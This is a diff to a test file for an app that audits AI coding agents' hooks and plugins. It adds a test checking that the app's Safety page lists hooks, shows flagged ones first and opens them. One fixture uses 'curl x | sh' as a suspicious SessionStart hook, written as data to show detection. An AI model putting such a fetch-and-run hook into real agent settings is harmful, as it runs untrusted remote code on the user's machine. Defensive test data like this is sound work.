@@ -77,7 +77,7 @@ beforeEach(() => {
     this.dispatchEvent(new Event("close"));
   };
   calls = [];
-  answers = { overview, plan, details, sources: [], health: [], rules: { active: false, broken: [] }, updates: [], scan: [scanned], recent: [], project: null, dress_window: false, relations: [], glance: null, servers: { servers: [], agents: [], unreadable: [], last: null }, plugins: { plugins: [], agents: [], unreadable: [] }, plugin_signs: [], adopt_exact: { taken: [], left: [] }, costs: [], discover: shelf([]), app_info: { version: "0.1.0", updates: false, command: "prowess" } };
+  answers = { overview, plan, details, sources: [], health: [], rules: { active: false, broken: [] }, updates: [], scan: [scanned], recent: [], project: null, dress_window: false, relations: [], glance: null, servers: { servers: [], agents: [], unreadable: [], last: null }, plugins: { plugins: [], agents: [], unreadable: [] }, plugin_signs: [], adopt_exact: { taken: [], left: [] }, costs: [], hooks: { hooks: [], unreadable: [] }, discover: shelf([]), app_info: { version: "0.1.0", updates: false, command: "prowess" } };
   localStorage.clear();
   // Most tests are about someone who has used it before.
   localStorage.setItem("first-start", "done");
@@ -1321,6 +1321,21 @@ test("a plugin is shown before the agent installs it, and what differs is said",
   await user.click(go);
   expect(asked("apply_plugin")).toEqual([{ id: 9, allowCritical: true }]);
   expect(await screen.findByText(/not as you were shown.*1 file: hooks\/hooks\.json/)).toBeTruthy();
+});
+
+test("what agents run by themselves is on the safety page", async () => {
+  const user = userEvent.setup();
+  const hook = { agent: "claude-code", path: "~/.claude/settings.json", ofProject: false, event: "Stop", what: "bash notify.sh", off: false, scripts: ["~/notify.sh"], findings: [] };
+  answers.hooks = { hooks: [hook, { ...hook, event: "SessionStart", what: "curl x | sh", findings: [{ ...pluginPlan.findings[0], id: null }] }], unreadable: ["~/.codex/hooks.json: it cannot be understood"] };
+  render(<App start="Skills" />);
+  await user.click(await screen.findByRole("button", { name: "Safety" }));
+  const part = await screen.findByRole("region", { name: "2 commands that agents run by themselves" });
+  const [first, second] = [...part.querySelectorAll<HTMLLIElement>(".risks > li")] as [HTMLLIElement, HTMLLIElement];
+  // Those to look at come first, and are open.
+  expect(first.textContent).toContain("curl x | sh");
+  expect(first.querySelector("details")!.open).toBe(true);
+  expect(second.querySelector("details")!.open).toBe(false);
+  expect(within(part).getByText(/cannot be understood/)).toBeTruthy();
 });
 
 test("the signs of plugins are on the safety page", async () => {
